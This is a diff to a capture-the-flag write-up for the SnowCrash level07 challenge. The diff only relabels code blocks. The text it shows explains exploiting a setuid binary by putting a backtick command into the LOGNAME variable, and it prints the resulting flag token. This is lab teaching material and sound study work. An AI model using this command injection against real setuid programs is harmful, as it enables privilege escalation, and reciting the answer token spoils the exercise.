@@ -1,6 +1,6 @@
 # Abstract
 
-```shell
+```console
 level07@SnowCrash:~$ export LOGNAME='`getflag`'
 level07@SnowCrash:~$ ./level07 
 Check flag.Here is your token : fiumuikeil55xe9cu4dood66h
@@ -14,7 +14,7 @@ Check flag.Here is your token : fiumuikeil55xe9cu4dood66h
 
 ## Initital indications
 
-```shell
+```console
 level07@SnowCrash:~$ ls -l
 total 12
 -rwsr-sr-x 1 flag07 level07 8805 Mar  5  2016 level07
@@ -35,7 +35,7 @@ On the left side we have the strings `"LOGNAME"`, directly followed by the previ
 
 Executing the file `level07` gives the following:
 
-```shell
+```console
 level07@SnowCrash:~$ ./level07 
 level07
 ```
@@ -66,7 +66,7 @@ We can see the environmental variable `LOGNAME`, that stores the actual user. Th
 
 We can now try to inject the command `getflag` directly as command into the variable. As `level07`should be executed as _flag07_ we should get the necessary password for the next level in the terminal.
 
-```shell
+```console
 level07@SnowCrash:~$ export LOGNAME='`getflag`'
 level07@SnowCrash:~$ ./level07 
 Check flag.Here is your token : fiumuikeil55xe9cu4dood66h
